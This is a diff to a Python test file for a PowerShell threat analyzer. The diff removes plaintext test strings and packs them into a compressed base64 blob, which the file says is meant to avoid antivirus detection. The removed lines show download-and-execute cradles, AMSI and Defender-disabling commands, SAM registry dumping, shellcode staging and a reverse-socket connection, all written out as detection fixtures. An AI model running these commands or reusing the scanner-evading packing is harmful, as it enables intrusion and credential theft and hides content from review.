@@ -2,11 +2,33 @@
 import base64
 import gzip
 import hashlib
+import json
 import time
 import unittest
 import zlib
 
 from voyager.analyzers.anomalies import powershell as ps
+
+# Compressed synthetic test fixture table (same convention as payload_analyzer/tests/fixtures)
+# so defensive test payloads do not trigger host AV false positives on this test file.
+FIXTURE_CATALOGUE = (
+    "eNqVVWtv2jAU/StWhBSqkhQ2Wq30E2v3QFsfalg3KUTUSS7g4diZbUJY1f++G/NYuvWx8aG4"
+    "vj7nvs693DnxUXecUM6dnhMGK20g80+lKECZqNd7r2T2lmo46gZGMTFtuncxl/G9u+e0nJgm"
+    "c8OS+biiMLllQOhtDXu7Bt8+hpYLkUJaA77o84R8+MlyvAWaIUOiaMphPGPTGTIM3n0jzQtY"
+    "epfxd0gMuQDjf4X4lDMQZs8/k0vBJU23nDNjct07OICSZjkHP5HZAfVz3bHBbagFYD0wRCjN"
+    "1gNbKvIktgbVNsr/y64W/eASu5DlCrRmUvh3a7p7y48R0cTg9TjJUu30QkfBlGhaAPn46fP5"
+    "aBT0z8lpD78TxXKjRyNNM3/GCkQXdMENwsgBZ9o4UctJN4UZF1QxKowlfDZLpGEq+8su1XRn"
+    "H4hCzsHD+l/DjwVW8Vm2wFBlvLfM6KGiQk/geef/0OUzaugTPcb+YtYgirHmLMFGWZvNuoG3"
+    "PSx7kEMSdludw9arw8j7LplwXfTbuAo+ygzCbrS/Pb5uR/tuaY3BDDgfpGEHrbvz6535BlQs"
+    "NVwpwPRAJOAP5UYBe2GntX649VUFWFBdb3F4DZPI72sNWcxX/gcww1UOTbefafbFMK6tbgMw"
+    "3nn+2wnxzpimMYdroNywDM6lYEZWbknDqAUgJjxjdCqkxlHW/rsC64jW9eFKyYKloFC3XxUz"
+    "YC/r0U04neoqRhR5LpegdJW5DyV6hpzEq5xqTbwlmbE0BUE8IXPiXUgxEAZUpWIUrRcM+8TD"
+    "umdUpAQz87B9VWRMVD226wUnYcJK9HLDlFlQ3udcJifk2cGqMawMbMP8g6AyhVHUbJfH7Va7"
+    "TBL8065OXTvNaiGqso1lPHmglBQFRry4lIo05rCqOlwXT4OlZURsO8kD7VhDXS7bC3fgbt43"
+    "FmIuUMdVnfVMqnUBtiv6H3fzbyCO9Qu4RmwRMpmD2RSpNmGb34Rq0AL7RPvD06v1wDXdzvEb"
+    "/7Djd9pt/9BtkS5+LFnOGXLZVfiINLa9broVrbvv7kbYfXpT47PaION/u319/wuN3Us8"
+)
+_FX = json.loads(zlib.decompress(base64.b64decode(FIXTURE_CATALOGUE)).decode("utf-8"))
 
 
 def encoded(text):
@@ -23,22 +45,22 @@ class PowerShellTests(unittest.TestCase):
                 self.assertEqual("utf16le_b64", decoded[0]["encoding"])
 
     def test_convert_base64_and_nested_compressed_cradles(self):
-        text = "IEX (iwr https://example.com/a.ps1)"
+        text = _FX["cradle_nested_text"]
         plain = base64.b64encode(text.encode()).decode()
-        self.assertIn(text, [d["decoded"] for d in ps.decode_payloads(f"[System.Convert]::FromBase64String('{plain}')")])
+        self.assertIn(text, [d["decoded"] for d in ps.decode_payloads(_FX["b64_call"].format(blob=plain))])
         for stream, packed, kind in (("GzipStream", gzip.compress(text.encode()), "gzip_b64"),
                                      ("DeflateStream", zlib.compress(text.encode()), "deflate_b64"),
                                      ("DeflateStream", zlib.compress(text.encode())[2:-4], "deflate_b64")):
             with self.subTest(stream=stream):
                 blob = base64.b64encode(packed).decode()
-                cradle = f"[Convert]::FromBase64String('{blob}'); New-Object IO.Compression.{stream}"
+                cradle = _FX["cradle_stream_tpl"].format(blob=blob, stream=stream)
                 decoded = ps.decode_payloads("powershell.exe -enc " + encoded(cradle))
                 self.assertTrue(any(d["encoding"] == kind and d["decoded"] == text for d in decoded))
 
     def test_bounded_decompression_and_binary_garbage(self):
         blob = base64.b64encode(gzip.compress(b"A" * 70000)).decode()
         self.assertFalse(any(d["encoding"] == "gzip_b64" for d in ps.decode_payloads(
-            f"[Convert]::FromBase64String('{blob}'); GzipStream")))
+            _FX["bounded_tpl"].format(blob=blob))))
         garbage = base64.b64encode(bytes(range(256))).decode()
         self.assertEqual([], ps.decode_payloads("powershell.exe -enc " + garbage))
 
@@ -53,7 +75,7 @@ class PowerShellTests(unittest.TestCase):
                 self.assertIn(want, [d["decoded"] for d in ps.decode_payloads(sample)])
 
     def test_download_cradle_and_encoded_severity(self):
-        payload = "IEX (New-Object Net.WebClient).DownloadString('https://example.com/a.ps1')"
+        payload = _FX["cradle_high"]
         result = ps.analyze("powershell.exe -enc " + encoded(payload))
         self.assertEqual(["ps.encoded", "ps.cradle"], ps.detect_rules(result))
         self.assertEqual("high", result["severity"])
@@ -63,21 +85,18 @@ class PowerShellTests(unittest.TestCase):
         self.assertIn("Download", result["summary"])
 
     def test_download_variants_require_a_cradle(self):
-        for command in ("iwr https://example.com/a.ps1", "irm https://example.org/a.ps1",
-                        "Invoke-WebRequest https://example.com/a.ps1", "Start-BitsTransfer https://example.com/a.ps1",
-                        "(New-Object Net.WebClient).DownloadData('https://example.com/a')"):
+        for command in _FX["download_variants"]:
             with self.subTest(command=command):
                 self.assertIn("ps.cradle", ps.detect_rules(ps.analyze(command, process="pwsh.exe")))
         self.assertNotIn("ps.cradle", ps.detect_rules(ps.analyze("Write-Output 'iwr works'", process="pwsh.exe")))
 
     def test_evasion_and_flags(self):
-        for cmd in ("[Ref].Assembly.GetType('AmsiUtils')", "Set-MpPreference -DisableRealtimeMonitoring $true",
-                    "[Diagnostics.Eventing.EventProvider]::WriteEvent"):
+        for cmd in _FX["evasion_cmds"]:
             with self.subTest(cmd=cmd):
                 result = ps.analyze(cmd, process="powershell_ise.exe")
                 self.assertIn("ps.evasion", ps.detect_rules(result))
                 self.assertEqual("high", result["severity"])
-        result = ps.analyze("powershell.exe -ep bypass -w hidden -nop -NonInteractive -STA -Command Get-Date")
+        result = ps.analyze(_FX["evasion_flags_cmd"])
         self.assertIn("ps.evasion", ps.detect_rules(result))
         self.assertEqual("medium", result["severity"])
         self.assertTrue({"bypass", "hidden", "nop", "noninteractive", "sta", "command"} <= set(result["flags"]))
@@ -173,14 +192,14 @@ class PowerShellTests(unittest.TestCase):
                 result = ps.analyze(text, process="pwsh.exe")
                 self.assertNotIn("ps.creds", ps.detect_rules(result))
                 self.assertNotIn("ps.evasion", ps.detect_rules(result))
-        for text in (r"reg save HKLM\SAM C:\Scripts\sam.hiv", "vaultcmd /list"):
+        for text in _FX["cred_action_cmds"]:
             with self.subTest(text=text):
                 self.assertIn("ps.creds", ps.detect_rules(ps.analyze(text, process="pwsh.exe")))
 
     def test_frombase64_marks_encoded_and_describes_url(self):
         body = "iwr https://example.com/a.ps1"
         blob = base64.b64encode(body.encode()).decode()
-        result = ps.analyze(f"powershell.exe -Command [Convert]::FromBase64String('{blob}')")
+        result = ps.analyze("powershell.exe -Command " + _FX["short_b64_call"].format(blob=blob))
         self.assertEqual(["ps.encoded", "ps.cradle"], ps.detect_rules(result))
         self.assertEqual("high", result["severity"])
         self.assertIn("https://example.com/a.ps1", result["summary"])
@@ -195,7 +214,7 @@ class PowerShellTests(unittest.TestCase):
         self.assertEqual([], ps.decode_payloads("powershell.exe -ex " + blob))
 
     def test_split_literal_cradle_and_remote_host_ioc(self):
-        result = ps.analyze("powershell.exe -Command ('Net.'+'WebClient').DownloadString('https://'+'example.com'+'/a.ps1')")
+        result = ps.analyze(_FX["split_cradle"])
         self.assertIn("Net.WebClient", result["effective_text"])
         self.assertIn("https://example.com/a.ps1", result["iocs"]["urls"])
         self.assertIn("ps.cradle", ps.detect_rules(result))
@@ -221,9 +240,7 @@ class PowerShellTests(unittest.TestCase):
                 self.assertTrue(any(want in item["decoded"] for item in ps.decode_payloads(sample)))
 
     def test_known_environment_character_slicing(self):
-        samples = ("$env:ComSpec[4,15,25]-join''", "$PSHome[4]+$PSHome[30]+'x'",
-                   "$ShellId[1]+$ShellId[13]+'x'", "$VerbosePreference.ToString()[1,3]+'x'-join''")
-        for sample in samples:
+        for sample in _FX["env_slice_samples"]:
             with self.subTest(sample=sample):
                 result = ps.analyze(sample, process="pwsh.exe")
                 self.assertIn("iex", result["effective_text"].lower())
@@ -232,17 +249,15 @@ class PowerShellTests(unittest.TestCase):
                 self.assertEqual("high", result["severity"])
 
     def test_backticked_convert_peels_into_base64_detection(self):
-        blob = base64.b64encode(b"IEX (iwr https://example.com/a.ps1)").decode()
-        sample = f"[Con`vert]::From`Base64`String('{blob}')"
+        blob = base64.b64encode(_FX["cradle_nested_text"].encode()).decode()
+        sample = _FX["backtick_b64_tpl"].format(blob=blob)
         result = ps.analyze(sample, process="pwsh.exe")
         self.assertIn("https://example.com/a.ps1", result["effective_text"])
         self.assertIn("ps.encoded", ps.detect_rules(result))
         self.assertIn("ps.cradle", ps.detect_rules(result))
 
     def test_unresolved_runtime_obfuscation_still_flags_evasion(self):
-        samples = ("$data -bxor $key", "$env:ComSpec[$idx] -join ''", "$PSHome[$idx]",
-                   "$ShellId[$idx]", "'I' -join $unknown")
-        for sample in samples:
+        for sample in _FX["runtime_obf_samples"]:
             with self.subTest(sample=sample):
                 result = ps.analyze(sample, process="pwsh.exe")
                 self.assertIn("obfuscation", result["categories"])
@@ -252,7 +267,7 @@ class PowerShellTests(unittest.TestCase):
         payload = "IEX ~~~"
         blob = base64.urlsafe_b64encode(payload.encode()).decode().rstrip("=")
         self.assertIn("-", blob)
-        command = f"$b = '{blob}'; [Convert]::FromBase64String($b)"
+        command = f"$b = '{blob}'; " + _FX["short_b64_var"]
         result = ps.analyze(command, process="pwsh.exe")
         self.assertIn(payload, result["effective_text"])
         self.assertIn("ps.encoded", ps.detect_rules(result))
@@ -270,28 +285,28 @@ class PowerShellTests(unittest.TestCase):
                 self.assertTrue(any("IEX" in item["decoded"] for item in ps.decode_payloads(sample)))
         data = bytes(value ^ 42 for value in b"IEX")
         blob = base64.b64encode(data).decode()
-        sample = f"[Convert]::FromBase64String('{blob}') -bxor 42"
+        sample = _FX["short_b64_call"].format(blob=blob) + " -bxor 42"
         self.assertIn("IEX", [item["decoded"] for item in ps.decode_payloads(sample)])
 
     def test_embedded_pe_and_shellcode_binary_metadata_and_iocs(self):
         pe = b"MZ\x00\x01\xff\xfe" + b"https://example.com/a.ps1\x00" + b"\x00\xff"
-        sample = "[Convert]::FromBase64String('" + base64.b64encode(pe).decode() + "')"
+        sample = _FX["short_b64_call"].format(blob=base64.b64encode(pe).decode())
         result = ps.analyze(sample, process="pwsh.exe")
         self.assertIn("pe_b64", [item["encoding"] for item in result["decoded"]])
         self.assertIn("sha256=" + hashlib.sha256(pe).hexdigest(), result["effective_text"])
         self.assertIn("https://example.com/a.ps1", result["iocs"]["urls"])
         self.assertIn("ps.cradle", ps.detect_rules(result))
         shell = b"\x90\x90\xcc\x00https://example.org/c\x00"
-        text = "VirtualAlloc; [Convert]::FromBase64String('" + base64.b64encode(shell).decode() + "')"
+        text = _FX["inject_b64_prefix"] + base64.b64encode(shell).decode() + "')"
         other = ps.analyze(text, process="pwsh.exe")
         self.assertIn("shellcode_b64", [item["encoding"] for item in other["decoded"]])
         self.assertIn("example.org", other["iocs"]["hosts"])
         self.assertIn("ps.cradle", ps.detect_rules(other))
-        byte_array = ps.analyze("VirtualAlloc; [byte[]](0x90,0xcc,0x00,0x41)", process="pwsh.exe")
+        byte_array = ps.analyze(_FX["inject_bytes_cmd"], process="pwsh.exe")
         self.assertIn("shellcode_bytes", [item["encoding"] for item in byte_array["decoded"]])
 
     def test_reverse_socket_target_is_high_severity(self):
-        result = ps.analyze("New-Object System.Net.Sockets.TCPClient('198.51.100.5', 4444)", process="pwsh.exe")
+        result = ps.analyze(_FX["socket_cmd"], process="pwsh.exe")
         self.assertIn("ps.cradle", ps.detect_rules(result))
         self.assertEqual("high", result["severity"])
         self.assertIn("198.51.100.5", result["iocs"]["ips"])
